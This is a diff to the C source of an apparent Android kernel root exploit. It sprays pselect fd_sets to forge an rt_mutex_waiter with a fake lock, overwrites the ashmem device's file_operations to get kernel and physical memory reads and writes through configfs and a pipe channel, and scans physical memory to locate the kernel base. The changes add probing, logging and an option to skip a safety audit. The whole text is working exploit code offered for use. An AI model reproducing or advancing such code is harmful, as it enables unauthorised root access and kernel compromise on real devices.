@@ -153,19 +153,61 @@ void open_selected_fds(
   FD_SET(PSELECT_ROUTE_NFDS - 1, ex);
 }
 
+static int fdset_words_per_set(void) {
+  /* core_sys_select() places read/write/exception sets contiguously in one
+   * kernel buffer, each FDS_BYTES(nfds) long.  Index the logical array with
+   * that real stride, not FD_SETSIZE: everything past the copied prefix never
+   * reaches the kernel. */
+  return (PSELECT_ROUTE_NFDS + 63) / 64;
+}
+
+static void fdset_put_global_word(fd_set *in, fd_set *out, fd_set *ex,
+                                  int global_word, uint64_t value) {
+  fd_set *sets[3] = {in, out, ex};
+  const int per_set = fdset_words_per_set();
+  int set = global_word / per_set;
+  int word = global_word % per_set;
+  if (set < 0 || set > 2 ||
+      word >= (int)(sizeof(fd_set) / sizeof(unsigned long))) {
+    return;
+  }
+  fdset_put_word(sets[set], word, value);
+}
+
 void prepare_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
   FD_ZERO(in);
   FD_ZERO(out);
   FD_ZERO(ex);
 
-  fdset_put_word(in, 0, fake_w0);
-  fdset_put_word(in, 1, 0);
-  fdset_put_word(in, 2, 0);
-  fdset_put_word(in, 3, 0);
-  fdset_put_word(ex, 0, text_addr(INIT_TASK));
-  fdset_put_word(ex, 1, fake_lock);
-  fdset_put_word(ex, 2, 3);
-  fdset_put_word(ex, 3, 0);
+  /*
+   * Compact rt_mutex_waiter (6.1, 0x58 bytes) is written as eleven qwords
+   * starting at logical fd-set qword SLIDE_PSELECT_WORD_SHIFT.  The shift is
+   * derived from the target frame layout: do_pselect keeps its fd_set copy at
+   * sp+0x50 in a 0x1c0 frame, futex_lock_pi keeps rt_mutex_waiter at sp+0x70
+   * in a 0x190 frame reached through 0x70 + 0x60 caller frames, so the waiter
+   * begins (0x70 - 0x60) - 0x20 = two qwords into the copied sequence.
+   */
+  struct {
+    int word;
+    uint64_t value;
+  } words[] = {
+      {0, fake_w0},
+      {1, 0},
+      {2, 0},
+      {3, 0},
+      {4, 0},
+      {5, 0},
+      {6, text_addr(INIT_TASK)},
+      {7, fake_lock},
+      {8, 3},
+      {9, 0},
+      {10, 0},
+  };
+  for (size_t i = 0; i < sizeof(words) / sizeof(words[0]); i++) {
+    fdset_put_global_word(in, out, ex,
+                          SLIDE_PSELECT_WORD_SHIFT + words[i].word,
+                          words[i].value);
+  }
 }
 
 void do_pselect_fake_lock_route(void) {
@@ -338,13 +380,195 @@ int install_child_root(int fd) {
   return install_pipe_physrw(fd) && install_android_root(fd);
 }
 
+#if defined(APP_FOPS_PROBE_DIAG) && APP_FOPS_PROBE_DIAG
+/*
+ * Read-only physical-base anchor.  For each candidate unslid kernel physical
+ * load, compute the physmap alias of system_unbound_wq and the ashmem misc
+ * device, then read them through BOTH the configfs channel and the reclaim
+ * pipe physical channel.  A correct base plus a working physical read gives
+ * wq.dfl_pwq (direct-map), a valid pwq->pool, misc minor=0xff and a non-null
+ * name pointer; wrong bases return zeros/garbage.  Performs no write.  Gated
+ * on RMS_ANCHOR=1 so the default probe path is unchanged.
+ */
+/*
+ * L0 anchor classification.  A short read returns 0 indistinguishably from a
+ * zero page; record the primitive byte-count separately so every anchor field
+ * is tagged:  F = primitive failed (n<8, channel dead), 0 = read 8B zero,
+ * P = read 8B direct pointer, G = read 8B non-pointer garbage.  This separates
+ * "wrong page / wrong base" from "read channel not working yet", instead of
+ * defaulting every zero to a misrouted page.
+ */
+typedef ssize_t (*anchor_rd_fn)(int, uintptr_t, void *, size_t);
+
+static ssize_t anchor_cfg_read(int fd, uintptr_t a, void *d, size_t n) {
+  return kernel_read_data(fd, a, d, n);
+}
+static ssize_t anchor_pipe_read(int fd, uintptr_t a, void *d, size_t n) {
+  return pipe_phys_read_data(fd, a, d, n);
+}
+
+static const char *anchor_class(ssize_t n, uint64_t v) {
+  if (n < 8) return "F";
+  if (v == 0) return "0";
+  return is_direct_ptr(v) ? "P" : "G";
+}
+
+static int anchor_read(int fd, uintptr_t addr, anchor_rd_fn rd,
+                       uint64_t *out, const char **cls) {
+  uint8_t b[8];
+  ssize_t n = rd(fd, addr, b, 8);
+  *out = (n == 8) ? *(uint64_t *)b : 0;
+  *cls = anchor_class(n, *out);
+  return (int)n;
+}
+
+static uintptr_t anchor_pfn(uintptr_t direct) {
+  return (direct - DIRECT_MAP_BASE) >> PAGE_SHIFT;
+}
+
+void phys_base_anchor_probe(int fd) {
+  static const uintptr_t bases[] = {
+    P0_KERNEL_PHYS_LOAD, 0x80000000ULL, 0xa0000000ULL,
+    0x88000000ULL, 0x90000000ULL, 0xb0000000ULL,
+  };
+  const uintptr_t off_wq = SYSTEM_UNBOUND_WQ_OFF;
+  const uintptr_t off_misc = ASHMEM_MISC_FOPS_OFF - 0x10;
+
+  for (size_t bi = 0; bi < sizeof(bases) / sizeof(bases[0]); bi++) {
+    uintptr_t base = bases[bi];
+    uintptr_t wq_phys = base + off_wq + slide_p0_offset;
+    uintptr_t wq_alias = P0_PAGE_OFFSET | (wq_phys - P0_PHYS_OFFSET);
+    uintptr_t misc_phys = base + off_misc + slide_p0_offset;
+    uintptr_t misc_alias = P0_PAGE_OFFSET | (misc_phys - P0_PHYS_OFFSET);
+
+    const char *c_dfl, *c_pool, *c_wq, *c_min, *c_name;
+    uint64_t dfl = 0, pool = 0, wq = 0, minor = 0, name = 0;
+    anchor_read(fd, wq_alias + WQ_DFL_PWQ_OFF, anchor_cfg_read, &dfl, &c_dfl);
+    if (is_direct_ptr(dfl)) {
+      anchor_read(fd, dfl + PWQ_POOL_OFF, anchor_cfg_read, &pool, &c_pool);
+      anchor_read(fd, dfl + PWQ_WQ_OFF, anchor_cfg_read, &wq, &c_wq);
+    } else {
+      c_pool = c_wq = "-";
+    }
+    anchor_read(fd, misc_alias, anchor_cfg_read, &minor, &c_min);
+    anchor_read(fd, misc_alias + 0x08, anchor_cfg_read, &name, &c_name);
+
+    const char *p_dfl, *p_pool, *p_min, *p_name;
+    uint64_t pdfl = 0, ppool = 0, pminor = 0, pname = 0;
+    anchor_read(fd, wq_alias + WQ_DFL_PWQ_OFF, anchor_pipe_read, &pdfl, &p_dfl);
+    if (is_direct_ptr(pdfl))
+      anchor_read(fd, pdfl + PWQ_POOL_OFF, anchor_pipe_read, &ppool, &p_pool);
+    else
+      p_pool = "-";
+    anchor_read(fd, misc_alias, anchor_pipe_read, &pminor, &p_min);
+    anchor_read(fd, misc_alias + 0x08, anchor_pipe_read, &pname, &p_name);
+
+    /* Reachability control: the leaked oracle page itself, through both channels. */
+    const char *o_cfg, *o_pipe;
+    uint64_t oval = 0, oval2 = 0;
+    anchor_read(fd, pipebuf_page_base, anchor_cfg_read, &oval, &o_cfg);
+    anchor_read(fd, pipebuf_page_base, anchor_pipe_read, &oval2, &o_pipe);
+
+    pr_warning("anchor base=%08zx wq_pfn=%lx misc_pfn=%lx pipebuf=%016zx "
+               "pipebuf_pfn=%lx oracle_read cfg=%s pipe=%s\n",
+               base, anchor_pfn(wq_alias), anchor_pfn(misc_alias),
+               pipebuf_page_base, anchor_pfn(pipebuf_page_base), o_cfg, o_pipe);
+    pr_warning("cfg  [%s]dfl=%016llx [%s]pool=%016llx [%s]wq=%016llx "
+               "[%s]minor=%llx [%s]name=%016llx\n",
+               c_dfl, (unsigned long long)dfl, c_pool,
+               (unsigned long long)pool, c_wq, (unsigned long long)wq,
+               c_min, (unsigned long long)(minor & 0xffffffff), c_name,
+               (unsigned long long)name);
+    pr_warning("pipe [%s]dfl=%016llx [%s]pool=%016llx [%s]minor=%llx "
+               "[%s]name=%016llx\n",
+               p_dfl, (unsigned long long)pdfl, p_pool,
+               (unsigned long long)ppool, p_min,
+               (unsigned long long)(pminor & 0xffffffff), p_name,
+               (unsigned long long)pname);
+  }
+}
+
+/*
+ * Wide physical-base sweep (RMS_PHYS_SCAN port): instead of trusting the
+ * fixed KERNEL_PHYS_LOAD, scan 2MB-aligned physical candidates over the DRAM
+ * window and validate the live workqueue chain wq -> dfl_pwq -> pool ->
+ * worklist through the reclaim-pipe physical primitive.  A real wq passes
+ * every range/consistency check; wrong bases return zeros/garbage.  Also
+ * dumps the oracle slab page via both channels as a reachability control.
+ * Read-only, fail-closed; gated on RMS_ANCHOR=1.
+ */
+void phys_base_scan_probe(int fd) {
+  uint8_t cbuf[8];
+  pr_warning("scan ctrl pipebuf_page_base=%016zx pipebuf_addr=%016zx\n",
+             pipebuf_page_base, pipebuf_addr);
+  for (int w = 0; w < 8; w++) {
+    uint64_t cfg = 0, pipe = 0;
+    cfg = kernel_read64(fd, pipebuf_page_base + (uintptr_t)w * 8);
+    if (pipebuf_addr &&
+        pipe_phys_read_data(fd, pipebuf_page_base + (uintptr_t)w * 8,
+                            cbuf, 8))
+      pipe = *(uint64_t *)cbuf;
+    pr_warning("scan ctrl w[%d] cfg=%016llx pipe=%016llx\n", w,
+               (unsigned long long)cfg, (unsigned long long)pipe);
+  }
+
+  int hits = 0;
+  for (uintptr_t p = 0x80000000ULL; p < 0xd0000000ULL; p += 0x200000ULL) {
+    uintptr_t alias = P0_PAGE_OFFSET | (p - P0_PHYS_OFFSET);
+    uint64_t wq = 0;
+    if (!pipebuf_addr || !pipe_phys_read_data(fd, alias, cbuf, 8))
+      continue;
+    wq = *(uint64_t *)cbuf;
+    if (!is_direct_ptr(wq) || (wq & 7)) continue;
+
+    uint8_t kb[0x200];
+    if (!pipe_phys_read_data(fd, wq, kb, 0x200)) continue;
+    uint64_t pwq = *(uint64_t *)(kb + WQ_DFL_PWQ_OFF);
+    if (!is_direct_ptr(pwq) || (pwq & 7)) continue;
+
+    uint8_t pb2[0x100];
+    if (!pipe_phys_read_data(fd, pwq, pb2, 0x100)) continue;
+    uint64_t pool = *(uint64_t *)(pb2 + PWQ_POOL_OFF);
+    uint64_t pwq_wq = *(uint64_t *)(pb2 + PWQ_WQ_OFF);
+    if (pwq_wq != wq || !is_direct_ptr(pool)) continue;
+
+    uint8_t pk[0x80];
+    if (!pipe_phys_read_data(fd, pool, pk, 0x80)) continue;
+    uint64_t wl0 = *(uint64_t *)(pk + POOL_WORKLIST_OFF);
+    uint64_t wl1 = *(uint64_t *)(pk + POOL_WORKLIST_OFF + 8);
+    if (!is_direct_ptr(wl0) || !is_direct_ptr(wl1)) continue;
+
+    hits++;
+    pr_warning("scan HIT phys_p=%08zx wq=%016llx pwq=%016llx pool=%016llx "
+               "wl0=%016llx wl1=%016llx\n",
+               p, (unsigned long long)wq, (unsigned long long)pwq,
+               (unsigned long long)pool, (unsigned long long)wl0,
+               (unsigned long long)wl1);
+    if (hits > 1) break;
+  }
+  pr_warning("scan complete hits=%d\n", hits);
+}
+#endif
+
+static void cfi_checkpoint(const char *stage) {
+  struct stat st;
+  pr_info("cfi checkpoint stage=%s\n", stage);
+  fflush(NULL);
+  if (fstat(STDOUT_FILENO, &st) == 0 && S_ISREG(st.st_mode)) {
+    fsync(STDOUT_FILENO);
+  }
+}
+
 int try_cfi_stage(void) {
   cfi_attempts++;
+  cfi_checkpoint("enter");
 #if defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE
   /* Use the S928 post-write boundary before the first fake-fops open. */
   pr_info("stage=verifying-kernel-access\n");
 #endif
+  cfi_checkpoint("before-open-ashmem");
   int fd = open_ashmem_device();
+  cfi_checkpoint("after-open-ashmem");
   int dirty = 0;
   int can_read_back = 0;
 
@@ -353,7 +577,7 @@ int try_cfi_stage(void) {
     cfi_last_errno = errno;
     return 0;
   }
-  uintptr_t misc_fops = data_addr(ASHMEM_MISC_FOPS);
+  uintptr_t misc_fops = data_addr(ASHMEM_MISC_FOPS + rmg_fops_target_delta);
   uint64_t pre_fops = 0;
   ssize_t pre_rb = configfs_read_once(
       fd, misc_fops, &pre_fops, sizeof(pre_fops));
@@ -363,17 +587,46 @@ int try_cfi_stage(void) {
                pre_rb, misc_fops, (unsigned long long)pre_fops,
                fake_fops, errno);
     fops_before = pre_fops;
+#if defined(APP_FOPS_PROBE_DIAG) && APP_FOPS_PROBE_DIAG
+    {
+      /* Discriminate "fake fops never installed" from "installed but the
+       * configfs count geometry is off": ashmem_read_iter at pos 0 returns 0
+       * on an empty memfd, and real ashmem has no .write_iter at all. */
+      char zprobe[8];
+      errno = 0;
+      ssize_t zr = pread(fd, zprobe, sizeof(zprobe), 0);
+      int zerr = errno;
+      /* probe21: read-only diagnostic; skip the configfs write probe. */
+      ssize_t zw = -1;
+      int we = EPERM;
+      uintptr_t alias = data_addr(ASHMEM_MISC_FOPS);
+      uintptr_t canon = text_addr(ASHMEM_MISC_FOPS);
+      pr_warning("fops probe pread0=%zd/%d write=%zd/%d "
+                 "alias=%016zx canon=%016zx fops=%016zx\n",
+                 zr, zerr, zw, we,
+                 alias, canon, fake_fops);
+      if (getenv("RMS_ANCHOR")) {
+        phys_base_anchor_probe(fd);
+      }
+    }
+#endif
     cfi_last_step = 4;
     cfi_last_errno = errno;
     goto fail;
   }
 
-  if (!audit_fake_fops_table(fd)) {
+  cfi_checkpoint("before-audit");
+  const int skip_audit = getenv("RMS_SKIP_CFI_AUDIT") != NULL;
+  if (skip_audit) {
+    pr_warning("cfi audit skipped by RMS_SKIP_CFI_AUDIT\n");
+  }
+  if (!skip_audit && !audit_fake_fops_table(fd)) {
     cfi_last_step = 12;
     cfi_last_errno = errno;
     goto fail;
   }
 
+  cfi_checkpoint("after-audit");
   char payload[] = "CFI_FRIENDLY_CONFIGFS_BIN_WRITE_OK";
   unsigned char payload_before[sizeof(payload)];
   if (!one_page_span(binwrite_target, sizeof(payload)) ||
@@ -396,6 +649,7 @@ int try_cfi_stage(void) {
   pr_info("cfi scratch span=%016zx-%016zx old=zero size=%zu\n",
           binwrite_target, binwrite_target + sizeof(payload) - 1,
           sizeof(payload));
+  cfi_checkpoint("before-scratch-write");
   ssize_t n =
     configfs_write_once(fd, binwrite_target, payload, sizeof(payload));
   cfi_write_ret = n;
@@ -408,6 +662,7 @@ int try_cfi_stage(void) {
   dirty = 1;
   cfi_dirty_seen = 1;
 
+  cfi_checkpoint("after-scratch-write");
   if (!repair_fake_fops_llseek(fd)) {
     cfi_last_step = 2;
     cfi_last_errno = errno;
@@ -416,6 +671,7 @@ int try_cfi_stage(void) {
   cfi_read_slot_ret = sizeof(uint64_t);
   can_read_back = 1;
 
+  cfi_checkpoint("after-llseek");
   char readback[sizeof(payload)];
   memset(readback, 0, sizeof(readback));
   ssize_t r =
@@ -429,6 +685,7 @@ int try_cfi_stage(void) {
     goto fail;
   }
 
+  cfi_checkpoint("after-readback");
 #if defined(APP_PHYS_P0_ORACLE) && APP_PHYS_P0_ORACLE
   if (!restore_p0_oracle_pages(fd)) {
     cfi_last_step = 10;
@@ -486,6 +743,7 @@ int try_cfi_stage(void) {
   return 1;
 #endif
 
+  cfi_checkpoint("before-pipe-physrw");
   pr_info("cfi starting pipe physrw\n");
 
 #if defined(APP_PHYS_P0_ORACLE) && APP_PHYS_P0_ORACLE
